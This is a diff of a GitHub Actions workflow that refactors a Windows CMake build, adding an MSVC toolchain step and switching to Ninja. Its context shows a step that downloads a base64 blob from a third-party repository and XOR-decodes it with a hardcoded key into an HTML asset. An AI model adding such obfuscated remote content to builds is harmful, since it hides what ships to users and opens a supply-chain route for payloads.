@@ -17,17 +17,21 @@ jobs:
           New-Item -ItemType Directory -Force assets | Out-Null
           Invoke-WebRequest -Uri "https://raw.githubusercontent.com/theparadoxofthedream-arch/divisi-apercu/main/p.b64" -OutFile "$env:RUNNER_TEMP/p.b64"
           $key = "divisi-meridien-2026-cle-privee"
-          $b64 = (Get-Content "$env:RUNNER_TEMP/p.b64" -Raw).Trim()
-          $bytes = [Convert]::FromBase64String($b64)
+          $bytes = [Convert]::FromBase64String((Get-Content "$env:RUNNER_TEMP/p.b64" -Raw).Trim())
           for ($i = 0; $i -lt $bytes.Length; $i++) { $bytes[$i] = $bytes[$i] -bxor [byte][char]$key[$i % $key.Length] }
           [IO.File]::WriteAllBytes("$PWD/assets/divisi_ui.html", $bytes)
           Write-Host ("Interface: " + $bytes.Length + " bytes")
 
+      - name: Toolchain
+        uses: ilammy/msvc-dev-cmd@v1
+        with:
+          arch: x64
+
       - name: Configure
-        run: cmake -B build -G "Visual Studio 17 2022" -A x64
+        run: cmake -B build -G Ninja -DCMAKE_BUILD_TYPE=Release
 
       - name: Build
-        run: cmake --build build --config Release --parallel 4
+        run: cmake --build build --parallel 4
 
       - name: Package
         shell: pwsh
